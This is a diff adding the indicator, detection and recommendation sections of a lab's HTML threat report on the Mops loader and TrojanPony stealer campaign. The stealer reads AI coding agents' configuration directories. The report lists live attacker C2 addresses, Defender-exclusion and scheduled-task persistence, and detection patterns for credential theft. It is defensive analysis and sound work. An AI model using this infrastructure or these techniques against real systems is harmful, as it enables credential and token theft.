+      <tr><td class="mono">registry</td><td class="mono">HKCU\Software\WinRAR\Libs</td><td>module cache stored as chunks</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">registry</td><td class="mono">HKCU\Software\Microsoft\EventSystem\System</td><td>C2 cache (IP or fallback domain)</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">task</td><td class="mono">\Microsoft\Location\MicrosoftUpdaterMachineCore</td><td>persistence</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">task</td><td class="mono">\Microsoft\Windows\EDP\ScheduledDef</td><td>persistence</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">task</td><td class="mono">\Microsoft\Windows\RegisterDeviceAccountChange\ProgramDataUpdate</td><td>persistence</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">task</td><td class="mono">\Microsoft\Windows\SoftwareProtectionPlatform\SvcRestartTaskWindowsLogins</td><td>persistence</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">campaign</td><td class="mono">6925266445</td><td>campaign ID in the loader config and in tasking</td><td><span class="tag-pill high">high</span></td></tr>
+    </tbody>
+  </table>
+  </div>
+
+  <p class="sec-note">One provenance note on the table above. <code>Global\RuntimeBrokerAds</code> and <code>Global\StealerLib</code> were both observed being created at runtime, which is why they carry high confidence. <code>Global\LoaderLib</code> was <strong>not</strong>: it belongs to the update/download module, and that module was never delivered, never obtained and never seen running in this case. The name rests on the loader's own static material rather than on an observation here, which is what the medium rating means. If you keep a strict evidence standard for your own indicator list, drop it.</p>
+
+  <div class="notice amber">
+    <span class="label">Read the status column before you paste anything into a blocklist</span>
+    <p>This list mixes live infrastructure with domains that are suspended, undelegated or <strong>sinkholed by CERT Polska</strong>. A flat paste is actively harmful: <code>verificator[.]cc</code> resolves into the NASK sinkhole at <code>195.187.6.53-55</code>, so blocking it buys nothing and alerting on the resolved address means alerting on your own hosts talking to a national CERT. The blocks below are split so that only the first is a blocklist. Everything else is a retrospective hunting list for proxy, DNS and firewall history.</p>
+  </div>
+
+  <h3>Machine-readable list 1 of 3 - live, safe to block (each entry checked on 2026-12-01)</h3>
+  <pre class="code">196.251.122.57
+45.91.202.146
+mops.to
+lavlavlavlavlavlav.duckdns.org
+http://45.91.202.146:408/task/Stealer
+http://mops.to:408/task/Stealer</pre>
+  <p class="sec-note">196.251.122.57 held the working control channel. 45.91.202.146 is the hardcoded module-delivery node; it answered nothing on 2026-12-01 but it is still what every build dials, so it belongs in the blocklist and in alerting rather than being written off. Only entries whose state we checked ourselves on that date are in this block.</p>
+
+  <h3>Machine-readable list 2 of 3 - unverified or historical, hunt in logs, do not block</h3>
+  <pre class="code">moooooooooooops.cv
+45.91.202.47
+89.105.213.118
+145.63.134.94
+192.162.199.167
+192.162.199.184
+mopsteam.cc
+mopsikimilie.cc
+genesis-hub.cc
+gitrm.sbs
+kernelscv.cfd
+shells.su</pre>
+  <p class="sec-note"><code>moooooooooooops[.]cv</code> is the C2 of the November build and is here for one reason only: unlike the entries in list 1, <strong>we did not check its state on 2026-12-01</strong>. It may well be live. Verify it yourself before treating it as either.</p>
+  <p class="sec-note">The two <code>.cc</code> C2 domains and <code>genesis-hub[.]cc</code> are in <code>clientHold</code>, <code>gitrm[.]sbs</code> and <code>kernelscv[.]cfd</code> in <code>serverHold</code>, <code>shells[.]su</code> was never delegated. 192.162.199.167 and .184 are on the Spamhaus DROP list, so a hit from your estate is worth investigating even though the nodes are not currently serving this campaign. Shared hosting ranges should not be blocked on the strength of this report.</p>
+
+  <h3>Machine-readable list 3 of 3 - sinkholed, alert only, never block</h3>
+  <pre class="code">verificator.cc</pre>
+  <p class="sec-note">A resolution of this name is still a reliable infection signal, because nothing legitimate asks for it. The addresses it resolves to (<code>195.187.6.53-55</code>) belong to the CERT Polska sinkhole and are deliberately kept out of every block above; adding them to a blocklist or an IP-based detection produces alerts on traffic to a national CERT and tells you nothing about the host.</p>
+
+  <h3>File and host indicators - no expiry</h3>
+  <pre class="code">3c110de70db7225573f6bd937a7704423bce6c03fad5fac3ea3fb5bacf130d50
+265994409a3dbd511ff5bd6a6d24dea5b089d41f1dea8dcaeaabccd530ea09dd
+c6e25ad06f8a958a57e96662ebd9940512b0def50435a2c62dca33e3d7e0c514
+d7415fedc5dc8953f7010a56e334d51eda27857470f76decd447509de204e6c6
+fe1d534c696f13b25caf2656074c5fe4129ded99fa41e051722323854deb1c2a
+Global\RuntimeBrokerAds
+Global\StealerLib
+Global\LoaderLib
+C:\ProgramData\Windows\Microsoft\RuntimeBroker.exe
+HKCU\Software\WinRAR\Libs
+HKCU\Software\Microsoft\EventSystem\System
+\Microsoft\Location\MicrosoftUpdaterMachineCore
+\Microsoft\Windows\EDP\ScheduledDef
+\Microsoft\Windows\RegisterDeviceAccountChange\ProgramDataUpdate
+\Microsoft\Windows\SoftwareProtectionPlatform\SvcRestartTaskWindowsLogins</pre>
+
+  <div class="notice">
+    <span class="label">On port 1488</span>
+    <p>14 and 88 are a known neo-Nazi numeric code, and a reader will notice. We have no evidence either way about why that port was chosen: it may be deliberate signalling, it may be arbitrary. Taken alone it is a weak profiling signal and nothing more, and no attribution is built on it anywhere in this report.</p>
+  </div>
+</section>
+
+<section>
+  <h2><span class="n">09</span> Detection</h2>
+
+  <div class="kql-head"><h3>KQL - Defender exclusions followed by gpupdate</h3><span class="kql-meta">DeviceProcessEvents &middot; T1562.001</span></div>
+  <pre class="code">// contains, not has: the tokenizer splits on hyphens, so `has "Add-MpPreference"`
+// looks for a term that does not exist and returns nothing at all.
+DeviceProcessEvents
+| where ProcessCommandLine contains "Add-MpPreference"
+| where ProcessCommandLine contains "ExclusionPath"
+| project Timestamp, DeviceName, AccountName,
+          InitiatingProcessFileName, InitiatingProcessId, ProcessCommandLine
+| order by Timestamp asc</pre>
+
+  <div class="kql-head"><h3>KQL - the same exclusion followed by gpupdate on the same host</h3><span class="kql-meta">DeviceProcessEvents &middot; correlation</span></div>
+  <pre class="code">let excl = DeviceProcessEvents
+| where ProcessCommandLine contains "Add-MpPreference"
+| where ProcessCommandLine contains "ExclusionPath"
+| project DeviceName, ExclTime = Timestamp, ExclCmd = ProcessCommandLine;
+DeviceProcessEvents
+| where FileName =~ "gpupdate.exe"
+| join kind=inner excl on DeviceName
+| where Timestamp between (ExclTime .. (ExclTime + 5m))
+| project ExclTime, GpupdateTime = Timestamp, DeviceName, ExclCmd, ProcessCommandLine</pre>
+
+  <div class="kql-head"><h3>KQL - scheduled tasks used for persistence</h3><span class="kql-meta">DeviceEvents &middot; T1053.005</span></div>
+  <pre class="code">// DeviceEvents has no TaskName column - for ScheduledTaskCreated the name sits
+// in AdditionalFields, so it has to be extracted before it can be matched.
+// has_any is correct here: the task names are single alphanumeric terms and the
+// tokenizer splits the full task path on its backslashes.
+DeviceEvents
+| where ActionType == "ScheduledTaskCreated"
+| extend TaskName = tostring(parse_json(AdditionalFields).TaskName)
+| where TaskName has_any ("MicrosoftUpdaterMachineCore","ScheduledDef",
+                          "ProgramDataUpdate","SvcRestartTaskWindowsLogins")
+| project Timestamp, DeviceName, InitiatingProcessFileName, InitiatingProcessCommandLine, TaskName</pre>
+
+  <div class="kql-head"><h3>KQL - RuntimeBroker.exe outside System32</h3><span class="kql-meta">DeviceProcessEvents &middot; T1036.005</span></div>
+  <pre class="code">DeviceProcessEvents
+| where FileName =~ "RuntimeBroker.exe"
+| where FolderPath startswith @"C:\ProgramData\"
+| project Timestamp, DeviceName, FolderPath, ProcessCommandLine, InitiatingProcessFileName</pre>
+
+  <div class="kql-head"><h3>KQL - non-standard C2 ports</h3><span class="kql-meta">DeviceNetworkEvents &middot; T1571</span></div>
+  <pre class="code">// Keep ConnectionFailed in: the 30 failed SYNs to the module-delivery node were
+// the clearest single signal in this case, and filtering to successful
+// connections would have discarded it.
+DeviceNetworkEvents
+| where RemotePort in (406,408,1488)
+| project Timestamp, DeviceName, InitiatingProcessFileName, InitiatingProcessFolderPath,
+          RemoteIP, RemoteUrl, RemotePort, ActionType
+| order by Timestamp asc</pre>
+
+  <div class="kql-head"><h3>KQL - module and C2 cache in the registry</h3><span class="kql-meta">DeviceRegistryEvents &middot; T1112</span></div>
+  <pre class="code">// has_any on a backslash-delimited path matches nothing: each path is several
+// terms, and has_any needs one term per element. contains is the working form.
+DeviceRegistryEvents
+| where ActionType in ("RegistryValueSet","RegistryKeyCreated")
+| where RegistryKey contains @"\Software\WinRAR\Libs"
+     or RegistryKey contains @"\Software\Microsoft\EventSystem"
+// WinRAR itself legitimately writes under its own key - the loader abusing it as
+// a module cache does not, so the writer is the discriminator here.
+| where InitiatingProcessFileName !in~ ("WinRAR.exe","Rar.exe","UnRAR.exe","WinRAR.ex_")
+| project Timestamp, DeviceName, ActionType, RegistryKey, RegistryValueName,
+          InitiatingProcessFileName, InitiatingProcessFolderPath</pre>
+
+  <div class="kql-head"><h3>YARA - three rules</h3><span class="kql-meta">loader DLL &middot; loader EXE &middot; stealer module</span></div>
+  <pre class="code">rule Mops_Libcurl_Sideloader_DLL {
+  strings:
+    $c1 = "curl_easy_setopt" ascii
+    $c2 = "curl_global_init" ascii
+    $c3 = "curl_easy_init" ascii
+    $c4 = "curl_easy_perform" ascii
+    $excl = "Add-MpPreference -ExclusionPath" ascii
+    $b64 = "cG93ZXJzaGVsbCAtQ29tbWFuZCAiQWRkLU1wUHJlZmVyZW5jZQ" ascii
+  condition:
+    // The curl_* exports are a file-type filter, not a verdict: every genuine
+    // libcurl build exports them, and the string "libcurl.dll" appears in its
+    // own version info. Only $excl and $b64 discriminate, so one is mandatory.
+    uint16(0) == 0x5a4d and (2 of ($c*)) and (1 of ($excl,$b64))
+}
+
+rule Mops_Loader_RuntimeBroker {
+  strings:
+    $clsid = "{3E5FC7F9-9A51-4367-9063-A120244FBEC7}" wide
+    $elev = "Elevation:Administrator!new:" wide
+    $chunk = "%s_%s_tempchunk_%d" ascii
+    $v1 = "Windows Runtime Library" wide
+    $v2 = "RuntimeBroker.exe" wide
+  condition:
+    uint16(0) == 0x5a4d and $clsid and $elev and $chunk and (1 of ($v*))
+}
+
+rule Mops_Stealer_Module {
+  strings:
+    $m1 = "Global\\StealerLib" ascii
+    $auth = "auth_ok" ascii
+    $proto = "stealer;" ascii
+    $b1 = "Mops Stealer V3" ascii
+    $b2 = "Redhive Stealer" ascii
+    $ai = "Applications/Ai/ClaudeCode/" ascii
+    $abe = "Google Chromekey1" wide
+  condition:
+    uint16(0) == 0x5a4d and $m1 and $auth and $proto and (1 of ($b1,$b2,$ai,$abe))
+}</pre>
+
+  <div class="kql-head"><h3>Suricata - network signatures</h3><span class="kql-meta">handshake &middot; exfiltration banner</span></div>
+  <pre class="code">alert tcp any any -&gt; any 406 (msg:"Mops loader WebSocket handshake (RFC sample key)";
+  flow:established,to_server;
+  content:"Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==";
+  content:"Upgrade: websocket"; nocase;
+  classtype:trojan-activity; sid:1000001; rev:1;)
+
+alert tcp any any -&gt; any 1488 (msg:"Mops stealer exfil banner";
+  flow:established,to_server; content:"stealer;"; depth:8;
+  classtype:trojan-activity; sid:1000002; rev:1;)
+
+# The bot ID is the C: volume serial, eight lowercase hex characters, and the
+# loader sends it verbatim as the User-Agent when fetching a module. No browser
+# or updater produces a User-Agent of that shape, so the regex alone is specific.
+alert http any any -&gt; any any (msg:"Mops loader module request, bot ID sent as User-Agent";
+  flow:established,to_server;
+  http.method; content:"GET";
+  http.uri; content:"/task/"; startswith;
+  http.user_agent; pcre:"/^[0-9a-f]{8}$/";
+  classtype:trojan-activity; sid:1000003; rev:1;)</pre>
+
+  <div class="notice amber">
+    <span class="label">Where the User-Agent signature will and will not fire</span>
+    <p>This is the cheapest signature in the report, and it is <strong>not available in Defender XDR</strong>. <code>DeviceNetworkEvents</code> carries the remote address, the port and the initiating process, but no HTTP headers - there is no User-Agent field to match on, so none of the KQL above can reach this indicator. It needs a sensor that parses HTTP: Suricata or Zeek inline, or proxy and web-gateway logs. The equivalent check in Zeek is <code>cat http.log | jq -r 'select(.user_agent | test("^[0-9a-f]{8}$"))'</code>. Suricata also has to be parsing HTTP on port 408; app-layer protocol detection normally handles that without a configuration change, but confirm it before relying on the rule.</p>
+    <p>The rule has a brittle half and a durable half, and they are worth separating. The <code>/task/</code> URI prefix and port 408 are <strong>configuration</strong> - one change at the operator's end and both are gone. The User-Agent shape is <strong>structural</strong>: it is the bot identifier the loader derives from the volume serial, and changing it means changing how bots are named across the whole campaign. If the path stops matching, drop the <code>http.uri</code> condition and keep the <code>pcre</code> on the User-Agent as a lower-confidence signal: an eight-character lowercase-hex User-Agent on an outbound HTTP request is anomalous on its own in almost any estate, and is worth a hunt even without the rest of the rule.</p>
+  </div>
+
+  <div class="kql-head"><h3>Detecting access to the agent directories - not a KQL query, and that is the point</h3><span class="kql-meta">Security 4663 &middot; T1552.001</span></div>
+  <p>The headline finding of this report is that the stealer reads AI agent configuration. There is no query for that above, because <strong>Defender XDR cannot see file reads</strong>: <code>DeviceFileEvents</code> reports created, modified, deleted and renamed, and Sysmon event 11 is <code>FileCreate</code>. Neither has a generic read event for an arbitrary path. Detecting the read itself needs Windows object-access auditing, turned on deliberately and scoped narrowly.</p>
+  <pre class="code"># One-time per host, elevated. A SACL produces nothing until the Object
+# Access subcategory is enabled, and it is off by default.
+auditpol /set /subcategory:"File System" /success:enable /failure:enable
+
+# Audit ACE for read access, inherited by everything under the directory.
+# Repeat for .codex and .gemini.
+$p   = "$env:USERPROFILE\.claude"
+$acl = Get-Acl -Path $p -Audit
+$ace = New-Object System.Security.AccessControl.FileSystemAuditRule(
+         "Everyone", "ReadData", "ContainerInherit,ObjectInherit", "None", "Success")
+$acl.AddAuditRule($ace)
+Set-Acl -Path $p -AclObject $acl</pre>
+  <pre class="code">// Security 4663 is not in the DeviceFileEvents schema - it arrives through the
+// Security log, so this is a Sentinel / SecurityEvent query, not Advanced Hunting.
+SecurityEvent
+| where EventID == 4663
+| where ObjectName contains @"\.claude"
+     or ObjectName contains @"\.codex"
+     or ObjectName contains @"\.gemini"
+// No trailing separator in the needles: a KQL verbatim string that ends in a
+// backslash is a parser edge worth avoiding, and the cost is that sibling
+// names such as .claude-backup match too. For a hunt that is acceptable.
+| project TimeGenerated, Computer, Account, ProcessName, ObjectName, AccessMask
+| order by TimeGenerated asc</pre>
+  <div class="notice amber">
+    <span class="label">Why there is no process allow-list in that query</span>
+    <p>The obvious next line would exclude the agents themselves, and we have deliberately not written it. These CLIs are commonly installed as Node packages, so the process reading <code>%USERPROFILE%\.claude</code> on a developer machine is frequently <code>node.exe</code> - which is also exactly what a masquerading reader would present. A process-name allow-list here excludes the attacker as readily as it excludes the agent. If you build one, key it on the full image path and the parent, not the file name, and accept that it is a weak control.</p>
+    <p>Be clear-eyed about cost as well. An agent reads its own configuration constantly, so 4663 on these directories is noisy by construction. This is a targeted control for a short list of high-value developer workstations, not an estate-wide default. If that is not affordable, <strong>detect the effect instead of the read</strong>: the outbound connection on 406 / 408 / 1488, the <code>stealer;</code> banner (Suricata sid 1000002), the bot-ID User-Agent, the two mutexes, the ProgramData copy, the Defender exclusions and the four scheduled tasks. Every one of those is in this section, every one is implementable in a standard EDR, and together they cover the same intrusion later in the chain but with far better signal.</p>
+    <p>One thing we did not establish: whether the stealer stages the archive on disk before sending it, or builds it in memory and streams it. If it stages, <code>DeviceFileEvents</code> would catch the write and that would be the cheapest endpoint-side detection in the whole case. Worth settling on a repeat run; we cannot settle it from the evidence we kept.</p>
+  </div>
+
+  <div class="notice amber">
+    <span class="label">Validation status of the queries above - read this before deploying them</span>
+    <p>The queries have been corrected for Advanced Hunting schema and KQL semantics, but <strong>none of them has been executed in a live tenant</strong>, and none has been baselined for false-positive volume. Two classes of defect were found and fixed in review rather than in a workspace, and both are worth knowing about because they are easy to reproduce. First, <code>DeviceEvents</code> has <strong>no <code>TaskName</code> column</strong>: for <code>ScheduledTaskCreated</code> the name lives in <code>AdditionalFields</code> and has to be extracted, or the query does not compile. Second, <code>has</code> and <code>has_any</code> are <strong>term operators, not substring operators</strong> - the tokenizer splits on hyphens and backslashes, so <code>has "Add-MpPreference -ExclusionPath"</code> and <code>has_any (@"\Software\WinRAR\Libs")</code> each return zero rows while looking like a clean query with no hits. That failure mode is more dangerous than a syntax error, because nothing tells you it happened. The scheduled-task names are also generic enough to collide with legitimate software. Treat all of this as hunting starting points to validate in your own tenant, not as production rules.</p>
+  </div>
+</section>
+
+<section>
+  <h2><span class="n">10</span> Confirmed versus not confirmed</h2>
+  <div class="verdict-grid">
+    <div class="yes">
+      <h4>Confirmed in the lab</h4>
+      <ul>
+        <li>Full handshake with the <strong>real</strong> C2, including campaign tasking: 17 unique <code>Stealer 1.0.4</code> tasks and 2 <code>Miner 1.0.2</code> tasks.</li>
+        <li>Stable bot ID derived from the C: volume serial number, reused as the HTTP User-Agent.</li>
+        <li>Four scheduled tasks as persistence; three boot-triggered.</li>
+        <li>Defender exclusions set for two ProgramData paths, followed by <code>gpupdate /force</code>.</li>
+        <li>Under controlled emulation: download and execution of our substituted module 1.0.3, and exfiltration of a 54&nbsp;179-byte ZIP.</li>
+        <li>Read and exfiltration of every planted canary, including the Claude Code, Codex and Gemini configurations.</li>
+        <li>Module delivery pinned to a hardcoded address, <code>45.91.202[.]146</code>:408, which was unresponsive on 2026-12-01 - a single-day observation, not a durable property of the campaign.</li>
+      </ul>
+    </div>
+    <div class="no">
+      <h4>Not confirmed</h4>
+      <ul>
+        <li><strong>Modules <code>Stealer 1.0.4</code> and <code>Miner 1.0.2</code> were never obtained.</strong> The C2 did not serve them and they are not publicly available. Their behaviour is unknown beyond the names and versions seen in tasking; the emulation used the 1.0.3 module we already had.</li>
+        <li>The real module download channel (408, hardcoded IP) was dead, so <strong>we never observed the genuine delivery path working</strong>.</li>
+        <li>Two exfiltration archives were produced in the same second and the second overwrote the first; one representative archive was kept.</li>
+        <li>Links between this family and earlier ClickFix campaigns were not investigated beyond what domain registration data and the CERT Polska sinkhole already show.</li>
+        <li><strong>Claude Code token theft.</strong> The recovered canary sat in <code>settings.json</code>, which is configuration. <code>%USERPROFILE%\.claude\.credentials.json</code>, where the token actually lives, is not in the archive, and the listing cannot distinguish an absent file from a skipped one. A string check of the stealer module for <code>.credentials.json</code> would settle it and has not been done.</li>
+        <li><strong>No source-forge or cloud token was recovered.</strong> The impact statement in section 12 treats such tokens as exposed on a compromised host, which is a reasonable operating assumption, not an observation from this run.</li>
+        <li>Attribution to a named actor was not attempted. The choice of port 1488 is noted in section 08 and deliberately not built on.</li>
+      </ul>
+    </div>
+  </div>
+</section>
+
+<section>
+  <h2><span class="n">11</span> Telemetry blind spots found in this case</h2>
+  <div class="notice">
+    <p><strong>Sysmon EID 3 logs established connections only.</strong> The failed SYNs to <code>45.91.202[.]146</code> - the single clearest sign that module delivery is broken - appeared only in pktmon and Procmon.</p>
+  </div>
+  <div class="notice">
+    <p><strong>No mainstream endpoint sensor records file reads.</strong> <code>DeviceFileEvents</code> in Defender XDR covers created, modified, deleted and renamed; Sysmon event 11 is <code>FileCreate</code>. The central finding of this case - a process reading an AI agent's configuration - therefore has <strong>no detection in the telemetry the rest of section 09 is written against</strong>. It needs a SACL and Security 4663, which is off by default and noisy once on, or an EDR with read telemetry. Section 09 gives the audit route and the cheaper alternative of detecting the effect rather than the read. This is the same class of problem as the missing User-Agent field, and it is worth checking against your own stack before any report's recommendation is treated as actionable.</p>
+  </div>
+  <div class="notice">
+    <p><strong>Procmon requires an interactive session</strong> (console or RDP). Without one there is no data on reads of the canary files, which is exactly the evidence that matters here.</p>
+  </div>
+  <div class="notice">
+    <p><strong>Defender XDR network telemetry carries no HTTP headers.</strong> <code>DeviceNetworkEvents</code> has the remote address, the port and the initiating process, and nothing else - so the single cheapest indicator in this case, the bot ID sent as the User-Agent on port 408, is invisible to every KQL query in section 09. Catching it requires Suricata, Zeek or proxy logs. It is worth knowing which of your indicators your primary EDR structurally cannot see.</p>
+  </div>
+  <div class="notice">
+    <p><strong>pktmon reports the same packet on several components</strong> (NDIS / vSwitch). Without de-duplication it is easy to count traffic wrong.</p>
+  </div>
+  <div class="notice">
+    <p><strong>Task Scheduler reported <code>LastTaskResult 267011</code></strong> (0x41303, "task has not yet run") even though the task had in fact started the process. Confirmation came from Sysmon EID 1, not from the scheduler API.</p>
+  </div>
+</section>
+
+<section>
+  <h2><span class="n">12</span> Risk and recommendations</h2>
+  <p><strong>Likelihood</strong> is high for development environments where AI agent skills and plugins are installed from public repositories without review. The campaign still has a live control channel and active domains, and the skills do work as advertised, so nothing looks wrong to the user.</p>
+  <p><strong>Impact</strong> is high. Confirmed in this run: browser credential stores, cookies and app-bound keys for Chrome and Edge, Firefox cookies, desktop wallet files, FileZilla server credentials, documents from the profile, and the configuration directories of three AI coding agents - including the live token stores of Codex and Gemini. A source-forge token was not among the recovered artefacts, but any such token reachable from a browser session or an agent configuration on the same host should be assumed lost, and that is the step at which one workstation becomes an organisation-wide problem: repository write access and CI secrets.</p>
+  <p><strong>Mitigating factor, with a date on it:</strong> on 2026-12-01 the hardcoded module-delivery node <code>45.91.202[.]146</code>:408 answered 30 SYNs with nothing, so new infections observed that day received tasking but no payload. This is the most perishable statement in the report - it describes one node on one day, and it stops being true the moment the operator restores it. Treat the family as fully capable. Some domains are suspended or sinkholed by CERT Polska; see the three lists in section 08 for which is which.</p>
+
+  <h3>Immediately</h3>
+  <ul>
+    <li>Treat any workstation on which such a skill or loader was run as compromised.</li>
+    <li>Rotate the tokens of every AI agent configured on the host - Anthropic, OpenAI and Google were the three observed - and invalidate browser sessions. Rotate source-forge and cloud tokens as well: none was recovered from the archive, but anything reachable from a browser session or an agent configuration on a compromised host has to be treated as exposed.</li>
+    <li>Remove the scheduled tasks and the copy in <code>C:\ProgramData\Windows\Microsoft\</code>.</li>
+    <li>Block the infrastructure listed in section 08.</li>
+  </ul>
+
+  <h3>Short term</h3>
+  <ul>
+    <li>Audit Defender exclusion paths across the estate - the exclusions survive removal of the malware.</li>
+    <li>Inventory which developer machines have AI CLI credentials on disk, and scope token lifetimes accordingly.</li>
+    <li>Review the provenance of installed agent skills and plugins.</li>
+  </ul>
+
+  <h3>Detection and monitoring</h3>
+  <ul>
+    <li>Treat reads of <code>%USERPROFILE%\.claude</code>, <code>%USERPROFILE%\.codex</code> and <code>%USERPROFILE%\.gemini</code> as a detection target, but note that <strong>no mainstream EDR records file reads</strong> - this needs a SACL and Security 4663 on a short list of developer machines, not an estate-wide rule. Section 09 has the audit configuration, the query, and the reasons a process allow-list does not work here. Where that is not affordable, detect the effect instead: the exfiltration banner and the non-standard ports.</li>
+    <li>Alert on outbound connections to ports 406, 408 and 1488.</li>
+    <li>Baseline the queries in section 09 before enabling them.</li>
+  </ul>
+</section>
+
+<section>
+  <h2><span class="n">13</span> Related reporting</h2>
+  <p>External sources reviewed on 2026-12-01: AIR Security (TrojanPony report), Krakz (Mops loader analysis), STEALINT (Mops/RedHive, French victimology, domains shells.su / verificator.cc / genesis-hub.cc), Broadcom/Symantec, Malpedia.</p>
+  <div class="notice steel">
+    <span class="label">What the novelty claim in the summary rests on</span>
+    <p>None of the sources above, as they stood on 2026-12-01, describes any of these three: the 406 / 408 / 1488 port split with <strong>module delivery pinned to a hardcoded address while the control channel fails over to a domain</strong>; the <strong>bot ID derived from the C: volume serial and reused verbatim as the HTTP User-Agent</strong>; or <strong>TrojanPony as a distribution campaign for the modular Mops loader rather than a family of its own</strong>. That is a statement about the sources we read, not about the literature as a whole: if one of the three is in fact documented somewhere we did not see, the novelty claim for that item falls. The lab observations behind each of them stand either way, and the canary evidence in section 06 does not depend on this claim at all.</p>
+  </div>
+  <p>CTI: ThreatFox tag <code>MopsStealer</code>, including IOC 2031114 (mopsteam.cc), 2034650 (196.251.122.57, WebSocket port 406) and 2061126 / 2061127 / 2061135 (payloads); CERT Polska warning list entry for verificator.cc; Spamhaus DROP for 192.162.199.167 and .184.</p>
+  <p>This is the first full Mops / TrojanPony case in this lab; there is no earlier internal report on the family.</p>
+</section>
+
+<div class="doc-footer">
+  <span class="label">Document metadata</span>
+  <div class="kvrow"><span class="k">Case ID</span><span class="v">HUNT-013</span></div>
+  <div class="kvrow"><span class="k">Analysis date</span><span class="v">2026-12-01</span></div>
+  <div class="kvrow"><span class="k">Classification</span><span class="v">TLP:CLEAR</span></div>
+  <div class="kvrow"><span class="k">Samples in evidence</span><span class="v">5 malicious, 1 legitimate signed carrier (GUP.exe), 1 lab-patched copy - 7 SHA-256 in total</span></div>
+  <div class="kvrow"><span class="k">Analysis tooling</span><span class="v">Ghidra 12.0.4, pefile, YARA, Sysmon, Procmon, pktmon, REMnux</span></div>
+
+  <div class="fblock">
+    <span class="label">Scope and mandate</span>
+    <p>Static analysis of five samples obtained from MalwareBazaar (tag <code>MopsStealer</code>) and one from the AIR report, followed by detonation of the EXE loader with real internet access, then detonation of both loader variants against a full C2 emulation on REMnux. The objective was to establish what the loader fetches, whether it executes a substituted module, and what the stealer collects. Attribution to a named actor was out of scope, as was analysis of the ClickFix delivery pages themselves. "We" throughout this document means this private DFIR lab, which is one analyst working with AI assistance, not a vendor team.</p>
+  </div>
+
+  <div class="fblock">
+    <span class="label">Egress posture during the live detonation</span>
+    <p>The first detonation ran with <strong>real internet access and no sinkhole</strong>, which is what makes the tasking evidence in section 05 possible: there is no other way to see what the operator is actually pushing. The cost is equally real and is stated here as part of the method. The operator's infrastructure completed a WebSocket handshake with this lab, recorded the bot registration <code>ready;9c260207</code>, and saw the source address the connection came from. Bot ID <code>9c260207</code> is now a value in that campaign's records, and the C2 logged the time at which an analyst machine appeared. Specific egress details for this lab are withheld from the public version of this report; anyone reproducing this should assume that the operator sees their source address, decide in advance whether that address is acceptable to expose, and use a fresh volume serial if the bot ID should not be correlatable with later work.</p>
+  </div>
+
+  <div class="fblock">
+    <span class="label">Retention and evidence gaps</span>
+    <p>Modules <code>Stealer 1.0.4</code> and <code>Miner 1.0.2</code> could not be obtained, so their behaviour is known only from names and versions in tasking. The genuine module download channel was dead during analysis, so the real delivery path was never observed working. Two exfiltration archives were written in the same second and the second overwrote the first; one representative archive was retained. The exfiltration archive itself is not published - it holds lab canaries only, but the file listing in section 06 conveys the same finding. Lab session identifiers and the raw packet capture are withheld from this public version.</p>
+  </div>
+
+  <table>
+    <thead><tr><th>Version</th><th>Date</th><th>Change</th></tr></thead>
+    <tbody>
+      <tr><td>1.0</td><td>2026-12-03</td><td>Public English version prepared from the internal TLP:AMBER report of 2026-12-01</td></tr>
+    </tbody>
+  </table>
+  <p>Portfolio material from a private DFIR lab. Not a commissioned report and not an opinion issued to any third party. Sensitive data is anonymised and exploitation details that would allow the attack to be reproduced are omitted.</p>
+</div>
+
+</div>
+<script src="assets/report.js" defer></script>
+</body>
+</html>
